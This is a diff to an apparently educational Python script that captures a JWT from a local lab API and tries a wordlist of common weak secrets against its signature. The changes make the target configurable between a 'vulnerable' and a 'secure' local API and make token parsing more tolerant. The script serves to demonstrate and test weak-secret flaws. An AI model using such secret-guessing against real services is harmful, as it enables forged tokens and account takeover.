@@ -19,9 +19,13 @@ Then:
 """
 
 import jwt
+import os
+
 import requests
 
-BASE_URL = "http://127.0.0.1:5050"
+# Target defaults to the vulnerable API (5050). For the secure API:
+#   TARGET_URL=http://127.0.0.1:5051 python <script>
+BASE_URL = os.environ.get("TARGET_URL", "http://127.0.0.1:5050")
 
 # Small wordlist of commonly used weak secrets.
 COMMON_SECRETS = [
@@ -45,7 +49,7 @@ def main():
         print("[-] Could not log in, aborting.")
         return
 
-    token = resp.json()["token"]
+    token = resp.json().get("token") or resp.json().get("access_token")
     print(f"\n[*] Captured token:\n    {token}\n")
 
     print("[*] Step 2: trying common secrets against the token signature")
